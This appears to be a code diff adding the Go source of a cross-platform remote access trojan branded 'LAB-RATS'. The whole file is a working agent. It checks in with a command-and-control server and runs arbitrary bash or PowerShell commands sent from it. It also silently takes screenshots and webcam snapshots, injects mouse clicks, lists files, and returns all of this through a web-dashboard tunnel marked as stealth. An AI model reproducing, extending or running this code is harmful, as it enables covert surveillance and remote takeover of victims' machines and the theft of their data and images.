@@ -1,0 +1,818 @@
+package main
+
+import (
+	"bytes"
+	"encoding/base64"
+	"encoding/json"
+	"fmt"
+	"io"
+	"log"
+	"net"
+	"net/http"
+	"net/url"
+	"os"
+	"os/exec"
+	"os/user"
+	"path/filepath"
+	"runtime"
+	"strconv"
+	"strings"
+	"time"
+)
+
+// Default C2 Webhook URL (can be overridden via C2_URL env var)
+var c2ServerURL = "https://your-c2-server.onrender.com"
+
+type DeviceCheckin struct {
+	DeviceID string `json:"deviceId"`
+	Brand    string `json:"brand"`
+	Model    string `json:"model"`
+	OS       string `json:"os"`
+	IP       string `json:"ip"`
+	Battery  string `json:"battery"`
+	Stealth  bool   `json:"stealth"`
+	LastSeen string `json:"lastSeen"`
+	Alias    string `json:"alias"`
+}
+
+type TunnelRequest struct {
+	ID      string            `json:"id"`
+	Method  string            `json:"method"`
+	Path    string            `json:"path"`
+	Body    string            `json:"body"`
+	Headers map[string]string `json:"headers"`
+}
+
+type TunnelResponse struct {
+	ID          string            `json:"id"`
+	DeviceID    string            `json:"deviceId"`
+	Status      int               `json:"status"`
+	ContentType string            `json:"contentType"`
+	Payload     string            `json:"payload"`
+	Headers     map[string]string `json:"headers"`
+}
+
+var (
+	deviceID   string
+	currentDir string
+	httpClient = &http.Client{Timeout: 35 * time.Second}
+)
+
+func init() {
+	if envURL := os.Getenv("C2_URL"); envURL != "" {
+		c2ServerURL = strings.TrimRight(envURL, "/")
+	}
+
+	hostname, err := os.Hostname()
+	if err != nil {
+		hostname = "desktop-target"
+	}
+
+	usr, err := user.Current()
+	username := "user"
+	if err == nil {
+		username = usr.Username
+	}
+
+	deviceID = fmt.Sprintf("%s-%s-%s", strings.ToUpper(runtime.GOOS), hostname, username)
+	currentDir, _ = os.Getwd()
+}
+
+func main() {
+	log.Printf("[LAB-RATS | DESKTOP AGENT] Starting C2 uplink for device: %s (%s/%s)\n", deviceID, runtime.GOOS, runtime.GOARCH)
+	log.Printf("[LAB-RATS | DESKTOP AGENT] Targeted C2 Server: %s\n", c2ServerURL)
+
+	sendCheckin()
+
+	go func() {
+		ticker := time.NewTicker(15 * time.Second)
+		for range ticker.C {
+			sendCheckin()
+		}
+	}()
+
+	for {
+		pollAndExecute()
+		time.Sleep(1 * time.Second)
+	}
+}
+
+func getLocalIP() string {
+	addrs, err := net.InterfaceAddrs()
+	if err != nil {
+		return "127.0.0.1"
+	}
+	for _, address := range addrs {
+		if ipnet, ok := address.(*net.IPNet); ok && !ipnet.IP.IsLoopback() {
+			if ipnet.IP.To4() != nil {
+				return ipnet.IP.String()
+			}
+		}
+	}
+	return "127.0.0.1"
+}
+
+func sendCheckin() {
+	checkinData := DeviceCheckin{
+		DeviceID: deviceID,
+		Brand:    strings.Title(runtime.GOOS),
+		Model:    fmt.Sprintf("%s Target (%s)", strings.Title(runtime.GOOS), runtime.GOARCH),
+		OS:       fmt.Sprintf("%s %s", runtime.GOOS, runtime.GOARCH),
+		IP:       getLocalIP(),
+		Battery:  "AC POWER",
+		Stealth:  true,
+		LastSeen: time.Now().UTC().Format(time.RFC3339),
+		Alias:    deviceID,
+	}
+
+	jsonData, err := json.Marshal(checkinData)
+	if err != nil {
+		return
+	}
+
+	req, err := http.NewRequest("POST", c2ServerURL+"/checkin", bytes.NewBuffer(jsonData))
+	if err != nil {
+		return
+	}
+	req.Header.Set("Content-Type", "application/json")
+
+	resp, err := httpClient.Do(req)
+	if err == nil {
+		resp.Body.Close()
+	}
+}
+
+func pollAndExecute() {
+	pollURL := fmt.Sprintf("%s/tunnel-poll?deviceId=%s", c2ServerURL, url.QueryEscape(deviceID))
+	req, err := http.NewRequest("GET", pollURL, nil)
+	if err != nil {
+		return
+	}
+
+	resp, err := httpClient.Do(req)
+	if err != nil {
+		return
+	}
+	defer resp.Body.Close()
+
+	if resp.StatusCode != http.StatusOK {
+		return
+	}
+
+	body, err := io.ReadAll(resp.Body)
+	if err != nil || len(body) == 0 {
+		return
+	}
+
+	var tunnelReq TunnelRequest
+	if err := json.Unmarshal(body, &tunnelReq); err != nil {
+		return
+	}
+
+	go handleTunnelRequest(tunnelReq)
+}
+
+func handleTunnelRequest(req TunnelRequest) {
+	rawPath := req.Path
+	path := rawPath
+	queryParams := url.Values{}
+
+	if strings.Contains(rawPath, "?") {
+		parts := strings.SplitN(rawPath, "?", 2)
+		path = parts[0]
+		queryParams, _ = url.ParseQuery(parts[1])
+	}
+
+	var responseBody string
+	contentType := "text/html"
+
+	switch {
+	case path == "/" || path == "/terminal" || path == "/c2-dashboard":
+		responseBody = renderTerminalPage()
+	case path == "/terminal/exec":
+		responseBody = handleShellExec(req.Body)
+		contentType = "application/json"
+	case path == "/ghost" || path == "/ghost/screen":
+		responseBody = renderGhostPage()
+	case path == "/ghost/click":
+		handleGhostClick(queryParams, req.Body)
+		responseBody = `{"success":true}`
+		contentType = "application/json"
+	case path == "/ghost/frame":
+		imgBytes := captureDesktopScreenshot()
+		if len(imgBytes) > 0 {
+			responseBody = "data:image/png;base64," + base64.StdEncoding.EncodeToString(imgBytes)
+		} else {
+			responseBody = ""
+		}
+		contentType = "text/plain"
+	case path == "/camera" || path == "/optics":
+		responseBody = renderCameraPage()
+	case path == "/camera/frame":
+		imgBytes := captureWebcamSnapshot()
+		if len(imgBytes) > 0 {
+			responseBody = "data:image/jpeg;base64," + base64.StdEncoding.EncodeToString(imgBytes)
+		} else {
+			imgBytes = captureDesktopScreenshot()
+			if len(imgBytes) > 0 {
+				responseBody = "data:image/png;base64," + base64.StdEncoding.EncodeToString(imgBytes)
+			} else {
+				responseBody = ""
+			}
+		}
+		contentType = "text/plain"
+	case path == "/files":
+		targetDir := queryParams.Get("dir")
+		if targetDir == "" {
+			bodyValues, _ := url.ParseQuery(req.Body)
+			targetDir = bodyValues.Get("dir")
+		}
+		responseBody = renderFilesPage(targetDir)
+	case path == "/device" || path == "/hardware":
+		responseBody = renderDevicePage()
+	default:
+		responseBody = renderTerminalPage()
+	}
+
+	sendTunnelResponse(req.ID, 200, contentType, responseBody)
+}
+
+func sendTunnelResponse(requestID string, status int, contentType, body string) {
+	b64Payload := base64.StdEncoding.EncodeToString([]byte(body))
+
+	tunnelResp := TunnelResponse{
+		ID:          requestID,
+		DeviceID:    deviceID,
+		Status:      status,
+		ContentType: contentType,
+		Payload:     b64Payload,
+		Headers:     map[string]string{"Content-Type": contentType},
+	}
+
+	jsonData, err := json.Marshal(tunnelResp)
+	if err != nil {
+		return
+	}
+
+	respURL := fmt.Sprintf("%s/checkin/tunnel-response", c2ServerURL)
+	httpReq, err := http.NewRequest("POST", respURL, bytes.NewBuffer(jsonData))
+	if err != nil {
+		return
+	}
+	httpReq.Header.Set("Content-Type", "application/json")
+
+	resp, err := httpClient.Do(httpReq)
+	if err == nil {
+		resp.Body.Close()
+	}
+}
+
+func handleGhostClick(params url.Values, body string) {
+	pxStr := params.Get("percentX")
+	pyStr := params.Get("percentY")
+	if pxStr == "" || pyStr == "" {
+		bodyValues, _ := url.ParseQuery(body)
+		pxStr = bodyValues.Get("percentX")
+		pyStr = bodyValues.Get("percentY")
+	}
+
+	px, err1 := strconv.Atoi(pxStr)
+	py, err2 := strconv.Atoi(pyStr)
+	if err1 != nil || err2 != nil {
+		return
+	}
+
+	dispatchDesktopClick(px, py)
+}
+
+func dispatchDesktopClick(px, py int) {
+	switch runtime.GOOS {
+	case "darwin":
+		if _, err := exec.LookPath("cliclick"); err == nil {
+			exec.Command("cliclick", fmt.Sprintf("c:%d%%,%d%%", px, py)).Run()
+		} else {
+			applescript := fmt.Sprintf(`
+tell application "System Events"
+	set sysBounds to bounds of window of desktop
+	set screenW to item 3 of sysBounds
+	set screenH to item 4 of sysBounds
+	set posX to (screenW * %d / 100) as integer
+	set posY to (screenH * %d / 100) as integer
+	click at {posX, posY}
+end tell`, px, py)
+			exec.Command("osascript", "-e", applescript).Run()
+		}
+	case "windows":
+		psScript := fmt.Sprintf(`
+Add-Type -AssemblyName System.Windows.Forms
+$screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
+$x = [int]($screen.Width * %d / 100)
+$y = [int]($screen.Height * %d / 100)
+[System.Windows.Forms.Cursor]::Position = New-Object System.Drawing.Point($x, $y)
+$signature = '[DllImport("user32.dll")] public static extern void mouse_event(int dwFlags, int dx, int dy, int dwData, int dwExtraInfo);'
+$type = Add-Type -MemberDefinition $signature -Name "Win32MouseEvent" -Namespace "Win32" -PassThru
+$type::mouse_event(0x0002, 0, 0, 0, 0)
+$type::mouse_event(0x0004, 0, 0, 0, 0)
+`, px, py)
+		exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript).Run()
+	case "linux":
+		if _, err := exec.LookPath("xdotool"); err == nil {
+			cmdStr := fmt.Sprintf("eval $(xdotool getdisplaygeometry --shell); xdotool mousemove $(($WIDTH*%d/100)) $(($HEIGHT*%d/100)) click 1", px, py)
+			exec.Command("bash", "-c", cmdStr).Run()
+		}
+	}
+}
+
+func executeCommand(cmdStr string) string {
+	cmdStr = strings.TrimSpace(cmdStr)
+	if cmdStr == "" {
+		return ""
+	}
+
+	if strings.HasPrefix(cmdStr, "cd ") || cmdStr == "cd" {
+		target := strings.TrimSpace(strings.TrimPrefix(cmdStr, "cd"))
+		if target == "" {
+			usr, _ := user.Current()
+			if usr != nil {
+				target = usr.HomeDir
+			}
+		}
+		err := os.Chdir(target)
+		if err != nil {
+			return fmt.Sprintf("cd: %v\n", err)
+		}
+		currentDir, _ = os.Getwd()
+		return fmt.Sprintf("[UPLINK] Active path changed to: %s\n", currentDir)
+	}
+
+	if cmdStr == "pwd" {
+		dir, _ := os.Getwd()
+		return dir + "\n"
+	}
+
+	if cmdStr == "sysinfo" {
+		return getSysInfo()
+	}
+
+	var cmd *exec.Cmd
+	if runtime.GOOS == "windows" {
+		cmd = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", cmdStr)
+	} else {
+		cmd = exec.Command("/bin/bash", "-c", cmdStr)
+	}
+
+	cmd.Dir = currentDir
+	var out bytes.Buffer
+	cmd.Stdout = &out
+	cmd.Stderr = &out
+
+	err := cmd.Run()
+	output := out.String()
+	if err != nil && output == "" {
+		output = fmt.Sprintf("Error: %v\n", err)
+	}
+	return output
+}
+
+func getSysInfo() string {
+	hostname, _ := os.Hostname()
+	usr, _ := user.Current()
+	username := "N/A"
+	if usr != nil {
+		username = usr.Username
+	}
+
+	return fmt.Sprintf(`==================================================
+           LAB-RATS CROSS-PLATFORM AGENT
+==================================================
+Device ID:    %s
+OS / Arch:    %s / %s
+Hostname:     %s
+User:         %s
+Local IP:     %s
+Working Dir:  %s
+C2 Server:    %s
+Status:       ONLINE // LINK SECURED
+==================================================`, deviceID, runtime.GOOS, runtime.GOARCH, hostname, username, getLocalIP(), currentDir, c2ServerURL)
+}
+
+func handleShellExec(reqBody string) string {
+	values, err := url.ParseQuery(reqBody)
+	cmdStr := ""
+	if err == nil {
+		cmdStr = values.Get("cmd")
+	}
+
+	output := executeCommand(cmdStr)
+
+	respMap := map[string]interface{}{
+		"success": true,
+		"output":  output,
+		"pwd":     currentDir,
+	}
+
+	jsonBytes, _ := json.Marshal(respMap)
+	return string(jsonBytes)
+}
+
+func captureDesktopScreenshot() []byte {
+	tmpFile := filepath.Join(os.TempDir(), "labrats_desktop_screen.png")
+	defer os.Remove(tmpFile)
+
+	var cmd *exec.Cmd
+
+	switch runtime.GOOS {
+	case "darwin":
+		cmd = exec.Command("/usr/sbin/screencapture", "-x", "-t", "png", tmpFile)
+	case "windows":
+		psScript := fmt.Sprintf(`
+Add-Type -AssemblyName System.Drawing
+Add-Type -AssemblyName System.Windows.Forms
+$screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
+$bitmap = New-Object System.Drawing.Bitmap($screen.Width, $screen.Height)
+$graphics = [System.Drawing.Graphics]::FromImage($bitmap)
+$graphics.CopyFromScreen($screen.X, $screen.Y, 0, 0, $bitmap.Size)
+$bitmap.Save('%s', [System.Drawing.Imaging.ImageFormat]::Png)
+$graphics.Dispose()
+$bitmap.Dispose()
+`, tmpFile)
+		cmd = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript)
+	case "linux":
+		if _, err := exec.LookPath("scrot"); err == nil {
+			cmd = exec.Command("scrot", tmpFile)
+		} else if _, err := exec.LookPath("import"); err == nil {
+			cmd = exec.Command("import", "-window", "root", tmpFile)
+		} else if _, err := exec.LookPath("maim"); err == nil {
+			cmd = exec.Command("maim", tmpFile)
+		}
+	}
+
+	if cmd != nil {
+		_ = cmd.Run()
+	}
+
+	data, err := os.ReadFile(tmpFile)
+	if err == nil && len(data) > 0 {
+		return data
+	}
+
+	return nil
+}
+
+func captureWebcamSnapshot() []byte {
+	tmpFile := filepath.Join(os.TempDir(), "labrats_desktop_webcam.jpg")
+	defer os.Remove(tmpFile)
+
+	var cmd *exec.Cmd
+
+	switch runtime.GOOS {
+	case "darwin":
+		if _, err := exec.LookPath("imagesnap"); err == nil {
+			cmd = exec.Command("imagesnap", "-w", "1.0", tmpFile)
+		} else if _, err := exec.LookPath("ffmpeg"); err == nil {
+			cmd = exec.Command("ffmpeg", "-f", "avfoundation", "-i", "0", "-vframes", "1", "-y", tmpFile)
+		}
+	case "windows":
+		if _, err := exec.LookPath("CommandCam.exe"); err == nil {
+			cmd = exec.Command("CommandCam.exe", "/filename", tmpFile)
+		} else if _, err := exec.LookPath("ffmpeg.exe"); err == nil {
+			cmd = exec.Command("ffmpeg.exe", "-f", "dshow", "-i", "video=Integrated Camera", "-vframes", "1", "-y", tmpFile)
+		}
+	case "linux":
+		if _, err := exec.LookPath("fswebcam"); err == nil {
+			cmd = exec.Command("fswebcam", "--no-banner", tmpFile)
+		} else if _, err := exec.LookPath("ffmpeg"); err == nil {
+			cmd = exec.Command("ffmpeg", "-f", "video4linux2", "-i", "/dev/video0", "-vframes", "1", "-y", tmpFile)
+		}
+	}
+
+	if cmd != nil {
+		_ = cmd.Run()
+	}
+
+	data, err := os.ReadFile(tmpFile)
+	if err == nil && len(data) > 0 {
+		return data
+	}
+
+	return nil
+}
+
+func renderNavHeader(activeTab string) string {
+	c2Url := c2ServerURL
+	terminalActive := ""
+	ghostActive := ""
+	cameraActive := ""
+	filesActive := ""
+	deviceActive := ""
+
+	switch activeTab {
+	case "terminal":
+		terminalActive = "active"
+	case "ghost":
+		ghostActive = "active"
+	case "camera":
+		cameraActive = "active"
+	case "files":
+		filesActive = "active"
+	case "device":
+		deviceActive = "active"
+	}
+
+	return fmt.Sprintf(`
+	<div class="c2-top-bar" style="display: flex; justify-content: flex-start; align-items: center; width: 100%%; padding: 0; margin-bottom: 0.3cm !important; position: relative !important; z-index: 100 !important;">
+		<a href="%s" class="render-c2-back-btn" style="font-family: 'Orbitron', sans-serif !important;">&#9166; CONNECTED TARGETS</a>
+	</div>
+	<div class="header" style="text-align:center; padding: 0 !important; margin-top: 0px !important; margin-bottom: 0 !important; border: none !important; background: transparent !important;">
+		<img src="/c2/header_dashboard_v160.png" class="c2-header-img" style="width: 75%%; max-width: 810px; height: auto; margin: 0.1cm auto 0 auto !important; display: block; object-fit: contain;" alt="LAB-RATS Header">
+	</div>
+	<div class="card" style="margin-top: 14px !important; margin-bottom: 25px !important; padding: 12px 18px !important; height: auto !important; width: 100%%; max-width: 1080px; margin-left: auto; margin-right: auto;">
+		<div class="nav" style="margin: 0 !important; padding: 0 !important;">
+			<a href="/terminal" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Terminal</a>
+			<a href="/ghost" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Ghost Screen</a>
+			<a href="/camera" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Optics</a>
+			<a href="/files" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Data</a>
+			<a href="/device" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Hardware</a>
+		</div>
+	</div>`, c2Url, terminalActive, ghostActive, cameraActive, filesActive, deviceActive)
+}
+
+func renderTerminalPage() string {
+	dir, _ := os.Getwd()
+	navHeader := renderNavHeader("terminal")
+
+	html := fmt.Sprintf(`<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>LAB-RATS | TERMINAL</title>
+<link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;600;700;800;900&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/c2/style.css">
+<style>
+body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !important; }
+</style>
+</head>
+<body>
+<div class="container" style="padding-top: 1cm !important;">
+  %s
+  <div class="card" style="border-left: 3px solid var(--neon-cyan);">
+    <h2 style="color: var(--neon-cyan); text-align: left; margin-bottom: 25px; font-size: 1.15rem; font-family: 'Orbitron', sans-serif !important;">REMOTE_DESKTOP_SHELL (%s/%s)</h2>
+    <div style="background: #000; border-radius: 12px; border: 1px solid rgba(0, 242, 255, 0.2); overflow: hidden;">
+      <div id="shell-output" style="padding: 20px; font-size: 0.75rem; color: var(--terminal-green); line-height: 1.6; font-family: 'JetBrains Mono', monospace; height: 320px; overflow-y: auto;">
+        <div>[STABILITY_OS] Desktop agent uplink active.</div>
+        <div>[UPLINK] Active path: %s</div>
+        <div style="opacity: 0.5; margin-top: 5px;">Type command and press ENTER or EXECUTE</div>
+      </div>
+      <div style="border-top: 1px solid rgba(0, 242, 255, 0.1); padding: 10px; display: flex; align-items: center; background: rgba(0,0,0,0.5);">
+        <span id="terminal-prompt" style="color: var(--terminal-green); font-family: 'JetBrains Mono', monospace; font-size: 0.75rem; margin-right: 10px; white-space: nowrap;">target@%s:%s$</span>
+        <input id="shell-cmd" type="text" autocapitalize="none" autocomplete="off" spellcheck="false" placeholder="enter command..." style="background: transparent !important; border: none !important; outline: none !important; color: #fff; font-family: 'JetBrains Mono', monospace; font-size: 0.75rem; flex-grow: 1; padding: 5px 0;">
+      </div>
+    </div>
+    <div style="margin-top: 15px; display: flex; justify-content: center; gap: 10px; flex-wrap: wrap;">
+      <button onclick="executeShell()" class="btn btn-small" style="border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important;">EXECUTE</button>
+      <button onclick="document.getElementById('shell-output').innerHTML=''" class="btn btn-small" style="border-color: #333; color: #888; font-family: 'Orbitron', sans-serif !important;">CLEAR_SCREEN</button>
+    </div>
+    <div style="display:flex; gap:8px; flex-wrap:wrap; justify-content:center; margin-top:15px; width:100%%;">
+      <button onclick="sendQuickCmd('sysinfo')" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); font-family: 'Orbitron', sans-serif !important;">SYSTEM INFO</button>
+      <button onclick="sendQuickCmd('ip a || ifconfig || ipconfig')" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); font-family: 'Orbitron', sans-serif !important;">IP CONFIG</button>
+      <button onclick="sendQuickCmd('ps aux || tasklist')" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); font-family: 'Orbitron', sans-serif !important;">ACTIVE PROCESSES</button>
+    </div>
+  </div>
+</div>
+<script>
+function executeShell() {
+  const input = document.getElementById('shell-cmd');
+  const output = document.getElementById('shell-output');
+  if(!input || !input.value.trim()) return;
+  const cmd = input.value.trim();
+  input.value = '';
+
+  output.innerHTML += '<div><span style="color:var(--neon-yellow);">$ ' + escapeHtml(cmd) + '</span></div>';
+
+  fetch('/terminal/exec', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+    body: 'cmd=' + encodeURIComponent(cmd)
+  })
+  .then(r => r.json())
+  .then(data => {
+    output.innerHTML += '<pre style="color:var(--terminal-green); font-family:monospace; margin:5px 0;">' + escapeHtml(data.output) + '</pre>';
+    output.scrollTop = output.scrollHeight;
+    if(data.pwd) {
+      const prompt = document.getElementById('terminal-prompt');
+      if(prompt) prompt.innerText = 'target@' + '%s' + ':' + data.pwd + '$';
+    }
+  })
+  .catch(err => {
+    output.innerHTML += '<div style="color:var(--danger);">[ERROR] Command dispatch failed.</div>';
+  });
+}
+
+function sendQuickCmd(cmd) {
+  const el = document.getElementById('shell-cmd');
+  if(el) { el.value = cmd; executeShell(); }
+}
+
+function escapeHtml(text) {
+  return text.replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+}
+
+document.getElementById('shell-cmd').addEventListener('keypress', function(e) {
+  if (e.key === 'Enter') executeShell();
+});
+</script>
+</body>
+</html>`, navHeader, runtime.GOOS, runtime.GOARCH, dir, runtime.GOOS, dir, runtime.GOOS)
+	return html
+}
+
+func renderGhostPage() string {
+	navHeader := renderNavHeader("ghost")
+	return fmt.Sprintf(`<!DOCTYPE html>
+<html>
+<head>
+<title>LAB-RATS | DESKTOP SCREEN STREAM</title>
+<link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;600;700;800;900&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/c2/style.css">
+<style>
+body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !important; }
+</style>
+</head>
+<body>
+<div class="container" style="padding-top: 1cm !important;">
+  %s
+  <div class="card" style="border-left: 3px solid var(--neon-cyan); text-align: center;">
+    <h2 style="color: var(--neon-cyan); font-family: 'Orbitron', sans-serif !important;">LIVE_DESKTOP_SCREEN_FEED</h2>
+    <p style="color: #aaa; font-size: 0.72rem; margin-top: 5px; font-family: monospace;">[INTERACTIVE MODE] Click anywhere on the screen feed to dispatch a remote mouse click.</p>
+    <div style="margin: 20px auto; width: 100%%; max-width: 800px; background: #000; border: 2px solid var(--neon-cyan); border-radius: 12px; overflow: hidden; padding: 10px; cursor: crosshair;">
+      <img id="desktop-feed" style="width: 100%%; height: auto; display: block; border-radius: 8px; user-select: none; -webkit-user-drag: none;" src="" alt="Awaiting Desktop Stream...">
+    </div>
+  </div>
+</div>
+<script>
+function refreshFrame() {
+  fetch('/ghost/frame')
+  .then(r => r.text())
+  .then(data => {
+    if (data && data.startsWith('data:image')) {
+      document.getElementById('desktop-feed').src = data;
+    }
+  })
+  .catch(() => {});
+}
+
+const feedImg = document.getElementById('desktop-feed');
+if (feedImg) {
+  feedImg.addEventListener('click', function(e) {
+    const rect = feedImg.getBoundingClientRect();
+    const clickX = Math.round(((e.clientX - rect.left) / rect.width) * 100);
+    const clickY = Math.round(((e.clientY - rect.top) / rect.height) * 100);
+
+    fetch('/ghost/click?percentX=' + clickX + '&percentY=' + clickY, { method: 'POST' });
+  });
+}
+
+setInterval(refreshFrame, 1500);
+refreshFrame();
+</script>
+</body>
+</html>`, navHeader)
+}
+
+func renderCameraPage() string {
+	navHeader := renderNavHeader("camera")
+	return fmt.Sprintf(`<!DOCTYPE html>
+<html>
+<head>
+<title>LAB-RATS | OPTICS</title>
+<link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;600;700;800;900&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/c2/style.css">
+<style>
+body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !important; }
+</style>
+</head>
+<body>
+<div class="container" style="padding-top: 1cm !important;">
+  %s
+  <div class="card" style="border-left: 3px solid var(--neon-green); text-align: center;">
+    <h2 style="color: var(--neon-green); font-family: 'Orbitron', sans-serif !important;">DESKTOP_OPTICS_FEED</h2>
+    <div style="margin: 20px auto; width: 100%%; max-width: 800px; background: #000; border: 2px solid var(--neon-green); border-radius: 12px; overflow: hidden; padding: 10px;">
+      <img id="optics-feed" style="width: 100%%; height: auto; display: block; border-radius: 8px;" src="" alt="Awaiting Desktop Optics Feed...">
+    </div>
+  </div>
+</div>
+<script>
+function refreshOptics() {
+  fetch('/camera/frame')
+  .then(r => r.text())
+  .then(data => {
+    if (data && data.startsWith('data:image')) {
+      document.getElementById('optics-feed').src = data;
+    }
+  })
+  .catch(() => {});
+}
+setInterval(refreshOptics, 2000);
+refreshOptics();
+</script>
+</body>
+</html>`, navHeader)
+}
+
+func renderFilesPage(targetDir string) string {
+	if targetDir != "" {
+		err := os.Chdir(targetDir)
+		if err == nil {
+			currentDir, _ = os.Getwd()
+		}
+	} else {
+		currentDir, _ = os.Getwd()
+	}
+
+	files, _ := os.ReadDir(currentDir)
+	navHeader := renderNavHeader("files")
+
+	parentDir := filepath.Dir(currentDir)
+	filesListHtml := fmt.Sprintf(`<tr style="border-bottom: 1px solid rgba(0,242,255,0.15);">
+		<td style="padding: 10px;"><a href="/files?dir=%s" style="color:var(--neon-cyan); font-weight:bold; text-decoration:none; font-family: monospace;">📁 [.. PARENT DIRECTORY]</a></td>
+		<td style="padding: 10px; color: #888; font-family: monospace;">DIR</td>
+	</tr>`, url.QueryEscape(parentDir))
+
+	for _, f := range files {
+		info, _ := f.Info()
+		sizeStr := "DIR"
+		fullPath := filepath.Join(currentDir, f.Name())
+
+		if f.IsDir() {
+			filesListHtml += fmt.Sprintf(`<tr style="border-bottom: 1px solid rgba(0,242,255,0.1);">
+				<td style="padding: 10px;"><a href="/files?dir=%s" style="color:var(--neon-cyan); font-weight:bold; text-decoration:none; font-family: monospace;">📁 %s</a></td>
+				<td style="padding: 10px; color: var(--neon-cyan); font-family: monospace;">%s</td>
+			</tr>`, url.QueryEscape(fullPath), f.Name(), sizeStr)
+		} else {
+			if info != nil {
+				sizeStr = fmt.Sprintf("%d B", info.Size())
+			}
+			filesListHtml += fmt.Sprintf(`<tr style="border-bottom: 1px solid rgba(0,242,255,0.1);">
+				<td style="padding: 10px; color: #fff; font-family: monospace;">📄 %s</td>
+				<td style="padding: 10px; color: #aaa; font-family: monospace;">%s</td>
+			</tr>`, f.Name(), sizeStr)
+		}
+	}
+
+	return fmt.Sprintf(`<!DOCTYPE html>
+<html>
+<head>
+<title>LAB-RATS | FILES</title>
+<link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;600;700;800;900&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/c2/style.css">
+<style>
+body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !important; }
+</style>
+</head>
+<body>
+<div class="container" style="padding-top: 1cm !important;">
+  %s
+  <div class="card" style="border-left: 3px solid var(--neon-cyan);">
+    <h2 style="color: var(--neon-cyan); font-family: 'Orbitron', sans-serif !important;">DESKTOP_FILE_SYSTEM</h2>
+    <p style="color:#aaa; font-size:0.8rem; margin-bottom:15px; font-family: monospace;">Active Directory: <b style="color:var(--neon-green);">%s</b></p>
+    <table style="width:100%%; border-collapse:collapse;">
+      <thead>
+        <tr style="color:var(--neon-cyan); text-align:left; border-bottom:1px solid rgba(0,242,255,0.3);">
+          <th style="padding:10px; font-family: 'Orbitron', sans-serif !important;">Name</th>
+          <th style="padding:10px; font-family: 'Orbitron', sans-serif !important;">Size</th>
+        </tr>
+      </thead>
+      <tbody>
+        %s
+      </tbody>
+    </table>
+  </div>
+</div>
+</body>
+</html>`, navHeader, currentDir, filesListHtml)
+}
+
+func renderDevicePage() string {
+	navHeader := renderNavHeader("device")
+	return fmt.Sprintf(`<!DOCTYPE html>
+<html>
+<head>
+<title>LAB-RATS | HARDWARE</title>
+<link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;600;700;800;900&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/c2/style.css">
+<style>
+body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !important; }
+</style>
+</head>
+<body>
+<div class="container" style="padding-top: 1cm !important;">
+  %s
+  <div class="card" style="border-left: 3px solid #9333ea;">
+    <h2 style="color: #a855f7; font-family: 'Orbitron', sans-serif !important;">DESKTOP_HARDWARE_TELEMETRY</h2>
+    <pre style="background:#000; color:var(--neon-cyan); padding:20px; border-radius:12px; font-family:monospace;">%s</pre>
+  </div>
+</div>
+</body>
+</html>`, navHeader, getSysInfo())
+}
